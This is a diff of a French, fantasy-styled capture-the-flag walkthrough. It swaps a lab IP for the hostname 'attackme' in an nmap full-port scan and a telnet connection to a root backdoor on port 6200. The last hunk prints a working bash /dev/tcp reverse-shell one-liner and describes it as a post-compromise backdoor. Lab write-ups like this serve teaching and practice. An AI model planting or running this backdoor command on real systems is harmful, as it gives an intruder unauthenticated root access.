@@ -11,7 +11,7 @@ Avant d’invoquer la magie, il faut observer les flux du réseau et identifier 
 
 Utilisez Nmap en mode complet pour scruter la cible :
 
-> nmap -p- -sV 192.168.99.131
+> nmap -p- -sV attackme
 
 Parmi les résultats, le port 6200/tcp attire l’attention.
 Aucun service connu n’est associé à ce port – un signe clair d’une porte personnalisée.
@@ -19,7 +19,7 @@ Aucun service connu n’est associé à ce port – un signe clair d’une porte
 Étape 2 : Le Miroir Sombre – Test de Connexion
 Le mage noir a laissé un passage caché derrière ce port. Pour l’explorer, invoquez telnet :
 
-> telnet 192.168.99.131 6200
+> telnet attackme 6200
 
 Tu viens d’obtenir un accès root immédiat sans authentification.
 La porte du Roi Sombre est ouverte.
@@ -62,8 +62,8 @@ L’inscription s’affiche en lettres anciennes... ta quête est accomplie.
 Cette backdoor est une interface réseau directe vers un shell root, souvent utilisée comme porte dérobée post-compromission.
 Elle peut être installée par une simple ligne shell :
 
-bash
-nohup /bin/bash -i >& /dev/tcp/192.168.99.131/6200 0>&1 &
+
+nohup /bin/bash -i >& /dev/tcp/attackme/6200 0>&1 &
 ou via un démon C minimaliste écoutant sur le port 6200 et exécutant /bin/sh avec EUID=0.
 Aucune authentification n’est requise : toute connexion Telnet ouvre un shell root instantané.
 
